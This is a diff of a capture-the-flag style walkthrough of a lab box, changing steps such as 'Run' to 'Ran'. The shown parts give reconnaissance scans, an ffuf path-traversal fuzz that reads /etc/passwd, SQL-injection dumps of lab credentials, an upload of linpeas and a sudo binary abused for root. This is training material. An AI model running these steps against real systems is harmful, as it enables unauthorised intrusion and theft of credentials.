@@ -2,7 +2,7 @@
 
 ## Initial access
 
-Run `autorecon` to enumerate open ports and services:
+Ran `autorecon` to enumerate open ports and services:
 
 ```
 sudo autorecon 192.168.149.209
@@ -20,7 +20,7 @@ Open ports discovered:
     - `http://192.168.149.209/css/`
     - `http://192.168.149.209/includes/`
 
-Browse to `http://192.168.149.209/display.php`, which contains a list of users. Extract the usernames from their email:
+Browsed to `http://192.168.149.209/display.php`, which contains a list of users. Extract the usernames from their email:
 
 ```
 marym
@@ -90,7 +90,7 @@ Crack the MD5 hash using [CrackStation](https://crackstation.net/): `admin:trans
 
 Log in as `admin` at `http://192.168.149.209/manage.php`. Redirected to `http://192.168.149.209/welcome.php`, which displays an error string of `File does not exist`, suggesting some form of file retrieval. The only new functionality is "Add Record."
 
-Perform parameter fuzzing to discover the file retrieval parameter:
+Performed parameter fuzzing to discover the file retrieval parameter:
 
 ```
 ffuf -u 'http://192.168.149.209/welcome.php?FUZZ=../../../../../../../etc/passwd' -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt -b 'PHPSESSID=iaulqmdauq5t346n6v3sdel3co' -fs 963
@@ -100,7 +100,7 @@ file                    [Status: 200, Size: 3365, Words: 71, Lines: 87, Duration
 
 The parameter `file` was discovered. The flags `-b` specifies the session cookie and `-fs` filters out responses of a specific size.
 
-Browse to `http://192.168.149.209/welcome.php?file=../../../../../../../etc/passwd` to confirm local file inclusion.
+Browsed to `http://192.168.149.209/welcome.php?file=../../../../../../../etc/passwd` to confirm local file inclusion.
 
 Further enumeration of the `search.php` SQL injection reveals the `StaffDetails` table columns and full staff details, as well as the `users` database with a `UserDetails` table containing additional usernames and password hashes:
 
@@ -128,7 +128,7 @@ janitor2  / Hawaii-Five-0
 
 Save the extracted usernames to `users.txt` and passwords to `passwords.txt`.
 
-Run a follow-up `nmap` scan:
+Ran a follow-up `nmap` scan:
 
 ```
 nmap -sS -p- -Pn 192.168.149.209
@@ -233,13 +233,13 @@ fredf@lab-pg-debian10-dc-9-242-099:~$ cat local.txt
 
 ## Privilege escalation
 
-Upload `linpeas.sh` to the target:
+Uploaded `linpeas.sh` to the target:
 
 ```
 scp linpeas.sh fredf@192.168.149.209:/tmp
 ```
 
-Run `linpeas.sh` to enumerate privilege escalation vectors:
+Ran `linpeas.sh` to enumerate privilege escalation vectors:
 
 ```
 fredf@lab-pg-debian10-dc-9-242-099:/tmp$ ./linpeas.sh
@@ -252,7 +252,7 @@ fredf may run the following commands on lab-pg-debian10-dc-9-242-099:
     (root) NOPASSWD: /opt/devstuff/dist/test/test
 ```
 
-Run the binary:
+Ran the binary:
 
 ```
 fredf@lab-pg-debian10-dc-9-242-099:/tmp$ sudo /opt/devstuff/dist/test/test
